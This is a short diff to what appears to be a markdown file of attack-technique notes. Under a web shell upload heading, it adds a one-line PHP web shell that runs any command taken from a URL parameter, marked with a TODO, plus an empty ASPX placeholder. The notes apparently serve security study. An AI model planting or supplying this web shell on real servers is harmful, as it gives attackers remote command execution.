@@ -39,6 +39,17 @@ Other ways to attack:
 
 attacker uploads webshell
 
+php
+```
+<?php system($_GET['cmd']); ?> // TODO: update this with working webshell, this may not work.
+```
+
+aspx
+```
+TODO: put webshell here
+```
+
+
 
 # client-side code attack 
 
